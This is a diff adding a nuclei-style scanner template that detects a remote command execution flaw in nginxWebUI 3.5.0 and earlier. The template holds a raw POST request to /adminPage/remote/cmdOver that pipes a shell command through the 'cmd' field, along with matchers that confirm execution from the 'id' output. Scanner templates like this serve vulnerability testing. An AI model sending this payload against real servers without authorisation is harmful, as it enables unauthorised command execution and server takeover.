@@ -1,0 +1,40 @@
+id: nginx-webui-rce
+name: nginxWebUI ≤ 3.5.0 - Remote Command Execution
+author: ritikchaddha
+severity: critical
+description: There is a command execution vulnerability in the nginxWebUI backend. After logging in to the backend, the attacker can execute any command to obtain server permissions.
+tags:
+- nginx
+- nginxwebui
+- webui
+- rce
+- vuln
+- nuclei
+references:
+- https://forum.butian.net/article/243
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /adminPage/remote/cmdOver HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    remoteId=local&cmd=start|id&interval=1'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:uid=\d+\(([^)]+)\) gid=\d+\(([^)]+)\))
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
